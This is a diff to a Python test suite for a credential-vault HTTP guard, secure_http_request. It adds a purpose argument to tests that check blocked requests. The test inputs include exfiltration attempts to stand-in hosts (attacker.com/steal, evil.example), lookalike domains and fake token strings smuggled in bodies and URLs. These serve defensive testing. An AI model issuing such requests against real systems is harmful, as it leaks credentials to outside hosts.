@@ -45,46 +45,46 @@ def _blocked(result: str, expected_reason: str) -> bool:
 
 def test_attack_exfil_to_attacker_host(victim):
     assert _blocked(
-        secure_http_request("adv-cred", "https://attacker.com/steal", method="GET"),
+        secure_http_request("adv-cred", "https://attacker.com/steal", method="GET", purpose="test"),
         "host not in allowed domains")
 
 
 def test_attack_domain_lookalike(victim):
     # github.com.attacker.com must NOT match the github.com suffix binding.
     assert _blocked(
-        secure_http_request("adv-cred", "https://github.com.attacker.com/repos/x", method="GET"),
+        secure_http_request("adv-cred", "https://github.com.attacker.com/repos/x", method="GET", purpose="test"),
         "host not in allowed domains")
 
 
 def test_attack_method_escalation(victim):
     assert _blocked(
-        secure_http_request("adv-cred", "https://api.github.com/repos/o/n", method="DELETE"),
+        secure_http_request("adv-cred", "https://api.github.com/repos/o/n", method="DELETE", purpose="test"),
         "method not in scope")
 
 
 def test_attack_path_escalation(victim):
     assert _blocked(
-        secure_http_request("adv-cred", "https://api.github.com/user/keys", method="GET"),
+        secure_http_request("adv-cred", "https://api.github.com/user/keys", method="GET", purpose="test"),
         "path not in scope")
 
 
 def test_attack_smuggle_secret_in_body(victim):
     smuggled = "AKIA" + "Q" * 16
     assert _blocked(
-        secure_http_request("adv-cred", "https://api.github.com/repos/o/n", method="GET", body=smuggled),
+        secure_http_request("adv-cred", "https://api.github.com/repos/o/n", method="GET", body=smuggled, purpose="test"),
         "secret in request")
 
 
 def test_attack_smuggle_secret_in_url(victim):
     smuggled = "ghp_" + "Z" * 36
     assert _blocked(
-        secure_http_request("adv-cred", f"https://api.github.com/repos/o/n?leak={smuggled}", method="GET"),
+        secure_http_request("adv-cred", f"https://api.github.com/repos/o/n?leak={smuggled}", method="GET", purpose="test"),
         "secret in request")
 
 
 def test_attack_plain_http_downgrade(victim):
     assert _blocked(
-        secure_http_request("adv-cred", "http://api.github.com/repos/o/n", method="GET"),
+        secure_http_request("adv-cred", "http://api.github.com/repos/o/n", method="GET", purpose="test"),
         "non-https url")
 
 
@@ -170,7 +170,7 @@ def test_attack_redirect_is_audited_as_blocked(victim, monkeypatch):
         })
 
     monkeypatch.setattr(server_mod, "run_isolated_request", fake_isolated)
-    result = secure_http_request("adv-cred", "https://github.com/repos/o/n", method="GET")
+    result = secure_http_request("adv-cred", "https://github.com/repos/o/n", method="GET", purpose="test")
     assert _blocked(result, "redirect blocked -> evil.example")
     assert "evil.example" in result
 
@@ -222,9 +222,9 @@ def test_attack_redirect_counts_toward_rate_limit(monkeypatch):
     vault.store("adv-rl", "ghp_" + "L" * 36, "github",
                 allowed_domains=["github.com"], rate_limit_per_min=1)
     try:
-        first = secure_http_request("adv-rl", "https://github.com/x", method="GET")
+        first = secure_http_request("adv-rl", "https://github.com/x", method="GET", purpose="test")
         assert _blocked(first, "redirect blocked")
-        second = secure_http_request("adv-rl", "https://github.com/x", method="GET")
+        second = secure_http_request("adv-rl", "https://github.com/x", method="GET", purpose="test")
         assert _blocked(second, "rate limit exceeded")
     finally:
         vault.delete("adv-rl")
